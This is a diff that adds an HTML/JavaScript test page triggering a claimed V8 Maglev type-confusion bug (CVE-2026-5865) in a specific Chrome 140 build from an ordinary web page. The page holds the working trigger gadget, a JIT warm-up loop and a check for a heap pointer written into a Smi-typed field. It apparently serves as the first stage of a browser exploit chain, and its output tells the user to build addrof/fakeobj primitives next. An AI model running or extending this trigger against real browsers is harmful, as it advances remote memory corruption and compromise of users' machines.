@@ -1,0 +1,130 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T13 — BuildCheckSmi elision trigger (CVE-2026-5865)</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+ .bad{color:#ff5555} .hi{color:#ffd54f} .dim{color:#8b949e}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T13 - minimal, self-contained test of the CVE-2026-5865 gadget ONLY.
+//
+// Why this one: CVE-2026-5865 (Maglev BuildCheckSmi ignored its `elidable`
+// parameter, fixed in Chrome 147.0.7727.55, V8 commit 433b2912c5cb) is reported
+// to affect Chrome 130-146, so this vehicle at 140.0.7339.207 is inside the
+// window. Unlike CVE-2026-6307 it does NOT go through JS<->Wasm deopt frame
+// materialisation - the mechanism that is structurally dead on this vehicle -
+// and the trigger needs no --allow-natives-syntax, so it can run from a real page.
+//
+// The gadget:
+//
+//     function blah(o, a, b, x) {
+//       let y; if (a) { y = x + 1 } else { y = 1 }
+//       const t = y | 0;              // 32-bit truncation hints y as Int32
+//       let z; if (b) { z = y } else { z = 1 }
+//       o.x = z;                      // store site asks for a real Smi check
+//       return t;
+//     }
+//
+// Maglev's typer narrows z to "Smi or narrower" based on `y | 0`, so pre-patch
+// BuildCheckSmi returns z unmodified instead of emitting the deopt-bearing
+// runtime check. With x = 0x3fffffff, y = 0x40000000 which does NOT fit in a
+// 31-bit Smi on a pointer-compressed build, so a HeapNumber pointer gets
+// written into a field whose representation was learned as Smi.
+//
+// Detection, without any exploitable primitive:
+//   * no confusion  -> the Smi check fires, Maglev deopts, obj.x === 0x40000000
+//   * bug fired     -> the field holds a HeapNumber POINTER but is read with a
+//                      Smi-typed load, so obj.x comes back as some other number
+//
+// A control object written the same way but never touched by an optimised store
+// tells us what a correct result looks like in the same run.
+
+const out = document.getElementById("out");
+const log = (s, cls) => {
+  const el = document.createElement("span");
+  if (cls) el.className = cls;
+  el.textContent = "\n" + s;
+  out.appendChild(el);
+};
+
+const MAX_SMI = 0x3fffffff;        // largest 31-bit Smi on a compressed build
+const EXPECT = MAX_SMI + 1;        // 0x40000000 - does not fit in a Smi
+const WARMUP_ITERS = (() => { const m = /[?&]w=(\d+)/.exec(location.search);
+  const v = m ? parseInt(m[1], 10) : 1200; return (v > 0 && v <= 400000) ? v : 1200; })();
+const ROUNDS = (() => { const m = /[?&]r=(\d+)/.exec(location.search);
+  const v = m ? parseInt(m[1], 10) : 1; return (v > 0 && v <= 200) ? v : 1; })();
+
+function sleep(ms) {
+  try {
+    const sab = new SharedArrayBuffer(4);
+    Atomics.wait(new Int32Array(sab), 0, 0, ms);
+  } catch (e) { /* SharedArrayBuffer may be unavailable; skipping the wait is fine */ }
+}
+
+function blah(o, a, b, x) {
+  let y;
+  if (a) { y = x + 1; } else { y = 1; }
+  const t = y | 0;
+  let z;
+  if (b) { z = y; } else { z = 1; }
+  o.x = z;
+  return t;
+}
+
+log("T13 - CVE-2026-5865 BuildCheckSmi elision, gadget only");
+log("warm-up iters : " + WARMUP_ITERS + "   rounds: " + ROUNDS);
+log("expect a clean run to read back exactly 0x" + EXPECT.toString(16));
+log("");
+
+// ---- control: the same store, never compiled into an optimised path --------
+const ctl = { x: 1 };
+ctl.x = EXPECT;
+const ctlRead = ctl.x;
+log("control (plain store)      : " + ctlRead + "  (0x" + Number(ctlRead).toString(16) + ")" +
+    (ctlRead === EXPECT ? "   <- correct" : "   <- !!"),
+    ctlRead === EXPECT ? "ok" : "bad");
+
+// ---- warm up so Maglev compiles blah with a Smi-typed field store ---------
+const warmup = { x: 1 };
+for (let i = 0; i < WARMUP_ITERS; i++) {
+  blah(warmup, true, true, i & 1023);
+  blah(warmup, false, true, i & 1023);
+  blah(warmup, true, false, i & 1023);
+}
+sleep(30);   // give Maglev's background compile a chance to land
+
+let fired = 0, attempts = 0, details = [];
+for (let r = 0; r < ROUNDS; r++) {
+  const obj = { x: 1 };
+  attempts++;
+  let err = null, v = null;
+  try {
+    blah(obj, true, true, MAX_SMI);
+    v = obj.x;
+  } catch (e) { err = String(e && e.message || e).slice(0, 90); }
+  if (err) { details.push("threw: " + err); continue; }
+  const ok = (v === EXPECT);
+  if (!ok) fired++;
+  details.push("0x" + (typeof v === "number" ? Number(v).toString(16) : String(v)));
+}
+
+log("");
+log("warmup object after warm-up: blah(warmup,true,true,1023) -> " + blah(warmup, true, true, 1023));
+log("");
+log("trigger rounds : " + attempts);
+log("read back      : " + details.join(", "));
+log("");
+
+if (fired > 0) {
+  log("RESULT: CONFUSION OBSERVED (" + fired + "/" + attempts + " rounds read back something other than 0x40000000)", "hi");
+  log("  => the Smi check was elided; a HeapNumber pointer sits in a Smi-typed field", "hi");
+  log("  => this vehicle is exploitable on this bug class. Next: build addrof/fakeobj on it.", "hi");
+} else {
+  log("RESULT: no confusion observed");
+  log("  every round read back exactly 0x40000000, i.e. the Smi check ran and", "dim");
+  log("  Maglev deopted as a patched build would.", "dim");
+  log("  Try a larger ?w= (e.g. 20000) or more rounds ?r=8 before concluding.", "dim");
+}
+</script>
